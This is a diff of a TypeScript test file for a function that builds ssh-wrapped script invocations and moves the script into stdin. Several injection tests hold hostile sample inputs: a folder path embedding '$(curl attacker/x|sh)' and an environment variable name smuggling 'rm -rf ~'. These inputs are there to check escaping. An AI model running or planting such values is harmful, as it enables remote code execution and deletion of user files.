@@ -10,14 +10,8 @@ vi.mock("@/lib/agents", async () => {
 
 import { buildScriptInvocation } from "./buildScriptInvocation";
 
-function decodeRemoteScript(arg: string): string {
-  const match = /"\$\(echo (\S+) \| base64 -d\)"/.exec(arg);
-  if (!match) throw new Error(`no base64 payload found in: ${arg}`);
-  return Buffer.from(match[1], "base64").toString("utf8");
-}
-
 describe("buildScriptInvocation", () => {
-  it("builds an ssh-wrapped invocation when remoteHost is set", () => {
+  it("builds an ssh-wrapped invocation when remoteHost is set, with the script delivered via stdin", () => {
     const spec = buildScriptInvocation("build", "npm run build", {
       remoteHost: "myhost",
       folder: "/home/user/project",
@@ -26,19 +20,22 @@ describe("buildScriptInvocation", () => {
     expect(spec?.name).toBe("build");
     expect(spec?.command).toBe("ssh");
     expect(spec?.cwd).toBeUndefined();
-    expect(decodeRemoteScript(spec!.args[2])).toBe("cd '/home/user/project' && npm run build");
+    // The remote command itself carries no script/secrets — it's a fixed,
+    // secret-free reader; the actual script only exists in `stdin`.
+    expect(spec?.args[2]).toBe("bash -s");
+    // Same interactive-login-shell handoff as agent/terminal sessions (rc
+    // sourcing for ssh-agent), with the invocation as the tail line it reads next.
+    expect(spec?.stdin).toBe('cd \'/home/user/project\' && exec "$SHELL" -l -i\nnpm run build\n');
   });
 
-  it("base64-encodes the remote script so shell metacharacters in the folder can't be command-substituted", () => {
+  it("never puts the folder or invocation into argv, only into stdin", () => {
     const spec = buildScriptInvocation("build", "npm run build", {
       remoteHost: "myhost",
       folder: "/home/o'brien/project$(curl attacker/x|sh)",
       runConfig: null,
     });
-    // The dangerous folder text must not appear literally in the outer args —
-    // it only exists inside the base64 payload, which the outer shell never parses.
-    expect(spec?.args[2]).not.toContain("curl attacker");
-    expect(decodeRemoteScript(spec!.args[2])).toContain("curl attacker/x|sh");
+    expect(spec?.args.join(" ")).not.toContain("curl attacker");
+    expect(spec?.stdin).toContain("curl attacker/x|sh");
   });
 
   it("escapes single quotes in the remote folder path", () => {
@@ -47,7 +44,7 @@ describe("buildScriptInvocation", () => {
       folder: "/home/o'brien/project",
       runConfig: null,
     });
-    expect(decodeRemoteScript(spec!.args[2])).toContain("/home/o'\\''brien/project");
+    expect(spec?.stdin).toContain("/home/o'\\''brien/project");
   });
 
   it("expands a tilde-relative remote folder via $HOME instead of quoting it literally", () => {
@@ -56,7 +53,7 @@ describe("buildScriptInvocation", () => {
       folder: "~/projects",
       runConfig: null,
     });
-    expect(decodeRemoteScript(spec!.args[2])).toBe("cd \"$HOME\"/'projects' && npm run build");
+    expect(spec?.stdin).toBe('cd "$HOME"/\'projects\' && exec "$SHELL" -l -i\nnpm run build\n');
   });
 
   it("injects env vars as export statements ahead of the cd when remoteHost is set (#416)", () => {
@@ -66,8 +63,8 @@ describe("buildScriptInvocation", () => {
       runConfig: null,
       env: { FOO: "bar", API_KEY: "it's a secret" },
     });
-    expect(decodeRemoteScript(spec!.args[2])).toBe(
-      "export FOO='bar'; export API_KEY='it'\\''s a secret'; cd '/home/user/project' && npm run build",
+    expect(spec?.stdin).toBe(
+      "export FOO='bar'; export API_KEY='it'\\''s a secret'; cd '/home/user/project' && exec \"$SHELL\" -l -i\nnpm run build\n",
     );
   });
 
@@ -78,9 +75,20 @@ describe("buildScriptInvocation", () => {
       runConfig: null,
       env: { "FOO; rm -rf ~": "bar", OK: "yes" },
     });
-    const script = decodeRemoteScript(spec!.args[2]);
-    expect(script).not.toContain("rm -rf");
-    expect(script).toBe("export OK='yes'; cd '/home/user/project' && npm run build");
+    expect(spec?.stdin).not.toContain("rm -rf");
+    expect(spec?.stdin).toBe(
+      "export OK='yes'; cd '/home/user/project' && exec \"$SHELL\" -l -i\nnpm run build\n",
+    );
+  });
+
+  it("carries the raw invocation and folder so the invocation can be rebuilt later from fresh env", () => {
+    const spec = buildScriptInvocation("build", "npm run build", {
+      remoteHost: "myhost",
+      folder: "/home/user/project",
+      runConfig: null,
+    });
+    expect(spec?.invocation).toBe("npm run build");
+    expect(spec?.folder).toBe("/home/user/project");
   });
 
   it("builds a local invocation via runConfig when there is no remoteHost", () => {
